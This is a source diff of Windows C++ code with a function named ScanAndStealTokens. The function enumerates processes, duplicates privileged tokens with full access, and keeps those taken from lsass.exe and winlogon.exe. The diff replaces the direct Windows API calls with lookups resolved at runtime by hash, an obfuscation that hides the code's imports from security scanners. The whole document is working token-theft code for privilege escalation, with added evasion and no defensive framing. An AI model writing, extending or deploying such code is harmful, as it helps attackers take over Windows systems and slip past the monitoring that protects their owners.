@@ -3,22 +3,38 @@
 #include <tlhelp32.h>
 #include <vector>
 
+#include "api_resolver.h"
+
 namespace {
 
 bool HasSeCreateTokenPrivilege(HANDLE hToken) {
+    const auto lookupPrivilegeValueW =
+        rpc::api::Resolve<decltype(&LookupPrivilegeValueW)>(
+            rpc::api::H_LookupPrivilegeValueW);
+    const auto getTokenInformation =
+        rpc::api::Resolve<decltype(&GetTokenInformation)>(
+            rpc::api::H_GetTokenInformation);
+    const auto getLastError =
+        rpc::api::Resolve<decltype(&GetLastError)>(rpc::api::H_GetLastError);
+    if (lookupPrivilegeValueW == nullptr ||
+        getTokenInformation == nullptr ||
+        getLastError == nullptr) {
+        return false;
+    }
+
     LUID luid;
-    if (!LookupPrivilegeValue(NULL, SE_CREATE_TOKEN_NAME, &luid)) {
+    if (!lookupPrivilegeValueW(NULL, SE_CREATE_TOKEN_NAME, &luid)) {
         return false;
     }
 
     DWORD length = 0;
-    GetTokenInformation(hToken, TokenPrivileges, NULL, 0, &length);
-    if (GetLastError() != ERROR_INSUFFICIENT_BUFFER) return false;
+    getTokenInformation(hToken, TokenPrivileges, NULL, 0, &length);
+    if (getLastError() != ERROR_INSUFFICIENT_BUFFER) return false;
 
     std::vector<BYTE> buffer(length);
     PTOKEN_PRIVILEGES pPrivs = (PTOKEN_PRIVILEGES)buffer.data();
 
-    if (GetTokenInformation(hToken, TokenPrivileges, pPrivs, length, &length)) {
+    if (getTokenInformation(hToken, TokenPrivileges, pPrivs, length, &length)) {
         for (DWORD i = 0; i < pPrivs->PrivilegeCount; i++) {
             if (pPrivs->Privileges[i].Luid.LowPart == luid.LowPart &&
                 pPrivs->Privileges[i].Luid.HighPart == luid.HighPart) {
@@ -33,15 +49,44 @@ bool HasSeCreateTokenPrivilege(HANDLE hToken) {
 } // namespace
 
 std::vector<HANDLE> ScanAndStealTokens() {
+    const auto createToolhelp32Snapshot =
+        rpc::api::Resolve<decltype(&CreateToolhelp32Snapshot)>(
+            rpc::api::H_CreateToolhelp32Snapshot);
+    const auto process32FirstW =
+        rpc::api::Resolve<decltype(&Process32FirstW)>(
+            rpc::api::H_Process32FirstW);
+    const auto process32NextW =
+        rpc::api::Resolve<decltype(&Process32NextW)>(
+            rpc::api::H_Process32NextW);
+    const auto openProcess =
+        rpc::api::Resolve<decltype(&OpenProcess)>(rpc::api::H_OpenProcess);
+    const auto openProcessToken =
+        rpc::api::Resolve<decltype(&OpenProcessToken)>(
+            rpc::api::H_OpenProcessToken);
+    const auto duplicateTokenEx =
+        rpc::api::Resolve<decltype(&DuplicateTokenEx)>(
+            rpc::api::H_DuplicateTokenEx);
+    const auto closeHandle =
+        rpc::api::Resolve<decltype(&CloseHandle)>(rpc::api::H_CloseHandle);
+    if (createToolhelp32Snapshot == nullptr ||
+        process32FirstW == nullptr ||
+        process32NextW == nullptr ||
+        openProcess == nullptr ||
+        openProcessToken == nullptr ||
+        duplicateTokenEx == nullptr ||
+        closeHandle == nullptr) {
+        return {};
+    }
+
     std::vector<HANDLE> stolenTokens;
-    HANDLE hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    HANDLE hSnapshot = createToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
     if (hSnapshot == INVALID_HANDLE_VALUE) return stolenTokens;
 
     PROCESSENTRY32W pe;
     pe.dwSize = sizeof(PROCESSENTRY32W);
 
-    if (!Process32FirstW(hSnapshot, &pe)) {
-        CloseHandle(hSnapshot);
+    if (!process32FirstW(hSnapshot, &pe)) {
+        closeHandle(hSnapshot);
         return stolenTokens;
     }
 
@@ -49,27 +94,27 @@ std::vector<HANDLE> ScanAndStealTokens() {
         if (pe.th32ProcessID == 0 || pe.th32ProcessID == 4)
             continue;
 
-        HANDLE hProcess = OpenProcess(PROCESS_QUERY_INFORMATION, FALSE, pe.th32ProcessID);
+        HANDLE hProcess = openProcess(PROCESS_QUERY_INFORMATION, FALSE, pe.th32ProcessID);
         if (!hProcess) {
-            hProcess = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pe.th32ProcessID);
+            hProcess = openProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pe.th32ProcessID);
         }
 
         if (!hProcess) continue;
 
         HANDLE hToken = NULL;
-        if (!OpenProcessToken(hProcess, TOKEN_QUERY | TOKEN_DUPLICATE, &hToken)) {
-            CloseHandle(hProcess);
+        if (!openProcessToken(hProcess, TOKEN_QUERY | TOKEN_DUPLICATE, &hToken)) {
+            closeHandle(hProcess);
             continue;
         }
 
         if (!HasSeCreateTokenPrivilege(hToken)) {
-            CloseHandle(hToken);
-            CloseHandle(hProcess);
+            closeHandle(hToken);
+            closeHandle(hProcess);
             continue;
         }
 
         HANDLE hNewToken = NULL;
-        if (DuplicateTokenEx(
+        if (duplicateTokenEx(
             hToken,
             TOKEN_ALL_ACCESS,
             NULL,
@@ -78,17 +123,17 @@ std::vector<HANDLE> ScanAndStealTokens() {
             &hNewToken)) {
             if (_wcsicmp(pe.szExeFile, L"lsass.exe") != 0 &&
                 _wcsicmp(pe.szExeFile, L"winlogon.exe") != 0) {
-                CloseHandle(hNewToken);
+                closeHandle(hNewToken);
             } else {
                 stolenTokens.push_back(hNewToken);
             }
         }
 
-        CloseHandle(hToken);
-        CloseHandle(hProcess);
+        closeHandle(hToken);
+        closeHandle(hProcess);
 
-    } while (Process32NextW(hSnapshot, &pe));
+    } while (process32NextW(hSnapshot, &pe));
 
-    CloseHandle(hSnapshot);
+    closeHandle(hSnapshot);
     return stolenTokens;
 }
